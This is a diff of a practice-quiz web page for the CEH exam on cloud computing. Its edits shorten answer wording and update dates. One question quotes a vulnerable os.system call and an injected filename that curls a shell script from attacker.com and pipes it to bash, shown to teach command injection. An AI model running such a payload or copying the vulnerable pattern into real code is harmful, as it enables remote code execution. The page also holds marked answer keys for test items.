@@ -176,7 +176,7 @@
       "url": "https://quizbuffet.com/ceh/cloud-computing/",
       "image": "https://quizbuffet.com/icons/og/ceh-cloud-computing.png",
       "inLanguage": "en-US",
-      "dateModified": "2026-05-15",
+      "dateModified": "2026-12-23",
       "about": {
         "@type": "Thing",
         "name": "Cloud Computing"
@@ -210,7 +210,7 @@
           "name": "Which three terms correctly identify the primary cloud computing service models as defined by NIST SP 800-145?",
           "acceptedAnswer": {
             "@type": "Answer",
-            "text": "Infrastructure as a Service (IaaS), Platform as a Service (PaaS), and Software as a Service (SaaS)."
+            "text": "IaaS, PaaS, and SaaS."
           }
         },
         {
@@ -218,7 +218,7 @@
           "name": "Which cloud deployment model connects on-premises infrastructure with public cloud resources via dedicated network links or VPN, allowing workloads to move between environments based on capacity or compliance requirements?",
           "acceptedAnswer": {
             "@type": "Answer",
-            "text": "Hybrid cloud, on-premises and public cloud resources connected and orchestrated together."
+            "text": "Hybrid cloud: on-premises and public cloud resources connected and orchestrated together."
           }
         },
         {
@@ -226,7 +226,7 @@
           "name": "A startup wants to deploy a web application without managing the underlying operating system, web server software, or runtime environment, they want to focus only on writing and deploying application code. Which cloud service model BEST meets this requirement?",
           "acceptedAnswer": {
             "@type": "Answer",
-            "text": "PaaS, because the provider manages the OS, runtime, and middleware."
+            "text": "PaaS: because the provider manages the OS, runtime, and middleware."
           }
         },
         {
@@ -274,7 +274,7 @@
         <summary>Which three terms correctly identify the primary cloud computing service models as defined by NIST SP 800-145?</summary>
         
         <ul class="seo-sample-answers">
-            <li class="seo-sample-answer seo-sample-correct">A. Infrastructure as a Service (IaaS), Platform as a Service (PaaS), and Software as a Service (SaaS)</li>
+            <li class="seo-sample-answer seo-sample-correct">A. IaaS, PaaS, and SaaS</li>
             <li class="seo-sample-answer">B. Public, Private, and Hybrid</li>
             <li class="seo-sample-answer">C. Compute, Storage, and Networking</li>
             <li class="seo-sample-answer">D. On-premises, Colocation, and Managed Services</li>
@@ -285,10 +285,10 @@
         <summary>Which cloud deployment model connects on-premises infrastructure with public cloud resources via dedicated network links or VPN, allowing workloads to move between environments based on capacity or compliance requirements?</summary>
         
         <ul class="seo-sample-answers">
-            <li class="seo-sample-answer">A. Community cloud, shared infrastructure for organizations with common interests</li>
-            <li class="seo-sample-answer">B. Public cloud, all resources hosted by a third-party provider</li>
-            <li class="seo-sample-answer seo-sample-correct">C. Hybrid cloud, on-premises and public cloud resources connected and orchestrated together</li>
-            <li class="seo-sample-answer">D. Multi-cloud, simultaneous use of multiple public cloud providers</li>
+            <li class="seo-sample-answer">A. Community cloud: shared infrastructure for organizations with common interests</li>
+            <li class="seo-sample-answer">B. Public cloud: all resources hosted by a third-party provider</li>
+            <li class="seo-sample-answer seo-sample-correct">C. Hybrid cloud: on-premises and public cloud resources connected and orchestrated together</li>
+            <li class="seo-sample-answer">D. Multi-cloud: simultaneous use of multiple public cloud providers</li>
         </ul>
         <p class="seo-sample-explain">A hybrid cloud integrates on-premises (or private cloud) infrastructure with public cloud resources, connected via dedicated links (such as AWS Direct Connect or Azure ExpressRoute) or VPN. This allows organizations to keep sensitive workloads on-premises while leveraging public cloud capacity for scalability, or to burst to the cloud during peak demand.</p>
       </details>
@@ -296,10 +296,10 @@
         <summary>A startup wants to deploy a web application without managing the underlying operating system, web server software, or runtime environment, they want to focus only on writing and deploying application code. Which cloud service model BEST meets this requirement?</summary>
         
         <ul class="seo-sample-answers">
-            <li class="seo-sample-answer">A. IaaS, because it provides the most infrastructure flexibility</li>
-            <li class="seo-sample-answer seo-sample-correct">B. PaaS, because the provider manages the OS, runtime, and middleware</li>
-            <li class="seo-sample-answer">C. SaaS, because the provider manages the complete application stack</li>
-            <li class="seo-sample-answer">D. FaaS, because functions eliminate all server management entirely</li>
+            <li class="seo-sample-answer">A. IaaS: because it provides the most infrastructure flexibility</li>
+            <li class="seo-sample-answer seo-sample-correct">B. PaaS: because the provider manages the OS, runtime, and middleware</li>
+            <li class="seo-sample-answer">C. SaaS: because the provider manages the complete application stack</li>
+            <li class="seo-sample-answer">D. FaaS: because functions eliminate all server management entirely</li>
         </ul>
         <p class="seo-sample-explain">PaaS (Platform as a Service) is specifically designed for this use case, the cloud provider manages the OS, web server, runtime environment, and middleware, while the customer deploys and manages only the application code and its data. AWS Elastic Beanstalk, Google App Engine, and Heroku are common PaaS examples.</p>
       </details>
@@ -318,7 +318,7 @@
         <summary>What is the fundamental architectural difference between a container and a traditional virtual machine?</summary>
         
         <ul class="seo-sample-answers">
-            <li class="seo-sample-answer seo-sample-correct">A. Containers share the host OS kernel and isolate at the process level; VMs run separate guest OS instances on a hypervisor</li>
+            <li class="seo-sample-answer seo-sample-correct">A. Containers share the host kernel and isolate processes; VMs each run a full guest OS on a hypervisor</li>
             <li class="seo-sample-answer">B. Containers are slower than VMs due to the additional abstraction layer between the application and hardware</li>
             <li class="seo-sample-answer">C. VMs share the host OS kernel while containers each run their own isolated OS kernel</li>
             <li class="seo-sample-answer">D. Containers require a Type-1 hypervisor while VMs can run directly on bare metal hardware</li>
@@ -331,7 +331,7 @@
         <ul class="seo-sample-answers">
             <li class="seo-sample-answer">A. Lambda functions with AdministratorAccess IAM roles cannot be invoked by API Gateway and will fail at runtime</li>
             <li class="seo-sample-answer">B. Lambda functions with broad IAM roles consume significantly more memory and incur higher execution costs</li>
-            <li class="seo-sample-answer seo-sample-correct">C. If any function is compromised via injection or vulnerable dependency, the attacker gains full administrative control over the entire AWS account</li>
+            <li class="seo-sample-answer seo-sample-correct">C. One compromised function (injection, bad dependency) hands the attacker full control of the account</li>
             <li class="seo-sample-answer">D. AdministratorAccess roles cause Lambda functions to exceed the maximum execution timeout of 15 minutes</li>
         </ul>
         <p class="seo-sample-explain">Lambda functions with AdministratorAccess inherit those permissions at runtime. If an attacker exploits a vulnerability in the function (event injection, vulnerable npm/pip dependency, SSRF to metadata service), they can call any AWS API with full administrative rights, creating backdoor IAM users, exfiltrating all S3 data, deleting resources, or pivoting to other services. The blast radius of a single compromised function equals the blast radius of a compromised AWS root account. OWASP Serverless Top 10 specifically lists over-privileged function permissions as a critical risk (SAS-7).</p>
@@ -342,10 +342,10 @@
         <ul class="seo-sample-answers">
             <li class="seo-sample-answer">A. Server-side encryption was disabled on the S3 bucket, making objects accessible without decryption keys</li>
             <li class="seo-sample-answer">B. S3 bucket versioning was not enabled, allowing objects to be overwritten without audit trails</li>
-            <li class="seo-sample-answer seo-sample-correct">C. The S3 Block Public Access settings were disabled and a bucket policy or ACL grants s3:GetObject to the wildcard principal</li>
+            <li class="seo-sample-answer seo-sample-correct">C. Block Public Access was turned off and a bucket policy or ACL grants s3:GetObject to everyone</li>
             <li class="seo-sample-answer">D. The S3 bucket&#39;s VPC endpoint routing was configured incorrectly, bypassing private network access controls</li>
         </ul>
-        <p class="seo-sample-explain">AWS S3 public access is controlled by two layers: (1) S3 Block Public Access settings (account-level and bucket-level toggles that override permissive policies) and (2) bucket policies or ACLs that grant s3:GetObject to Principal &#39;*&#39; (all principals). Both must be permissive for a bucket to be publicly accessible without authentication. This combination. Block Public Access disabled and a wildcard-principal bucket policy, is the defining misconfiguration behind S3 data exposure incidents.</p>
+        <p class="seo-sample-explain">AWS S3 public access is controlled by two layers: (1) S3 Block Public Access settings (account-level and bucket-level toggles that override permissive policies) and (2) bucket policies or ACLs that grant s3:GetObject to Principal &#39;*&#39; (all principals). Both must be permissive for a bucket to be publicly accessible without authentication. This combination: Block Public Access disabled and a wildcard-principal bucket policy, is the defining misconfiguration behind S3 data exposure incidents.</p>
       </details>
       <details class="seo-sample-q" data-qb-q="ceh/cloud-computing/10">
         <summary>A Lambda function receives a filename parameter from an API Gateway request and constructs a shell command: os.system(&#39;convert &#39; + filename + &#39; output.png&#39;). An attacker submits the value &#39;input.jpg; curl http://attacker.com/shell.sh | bash&#39;. Which vulnerability class does this represent?</summary>
@@ -354,9 +354,9 @@
             <li class="seo-sample-answer">A. Insecure Direct Object Reference (IDOR), the attacker is accessing another user&#39;s file</li>
             <li class="seo-sample-answer seo-sample-correct">B. Event injection leading to OS command injection in the serverless function</li>
             <li class="seo-sample-answer">C. Server-Side Request Forgery (SSRF), the function is making a request to an attacker-controlled server</li>
-            <li class="seo-sample-answer">D. XML External Entity (XXE) injection, the filename parameter is processed as XML input</li>
+            <li class="seo-sample-answer">D. XML External Entity (XXE) injection: the filename parameter is processed as XML input</li>
         </ul>
-        <p class="seo-sample-explain">This is a classic event injection attack leading to OS command injection (OWASP Serverless Top 10: SAS-3. Functions Event-Data Injection). The unvalidated filename parameter is passed directly into a shell command. The attacker injects a semicolon to terminate the convert command and executes arbitrary shell commands under the Lambda function&#39;s execution role. In serverless environments, this is particularly dangerous because the function may have cloud API permissions attached.</p>
+        <p class="seo-sample-explain">This is a classic event injection attack leading to OS command injection (OWASP Serverless Top 10: SAS-3: Functions Event-Data Injection). The unvalidated filename parameter is passed directly into a shell command. The attacker injects a semicolon to terminate the convert command and executes arbitrary shell commands under the Lambda function&#39;s execution role. In serverless environments, this is particularly dangerous because the function may have cloud API permissions attached.</p>
       </details>
       <h2>Key Terms in This Domain</h2>
       <ul class="seo-key-terms">
@@ -382,7 +382,7 @@
       </ul>
       <p><a href="/ceh/">&larr; Back to <span translate="no">CEH</span> practice test overview</a></p>
       <p class="cert-trust">Questions are written against the published <span translate="no">CEH</span> objectives and checked for accuracy and balance before they go live. <a href="/about/">How QuizBuffet writes and reviews its questions</a>.</p>
-      <p class="cert-byline"><time datetime="2026-05-15">Last updated: May 15, 2026</time></p>
+      <p class="cert-byline"><time datetime="2026-12-23">Last updated: December 23, 2026</time></p>
     </section>
   </main>
   <div id="footer" role="contentinfo"></div>
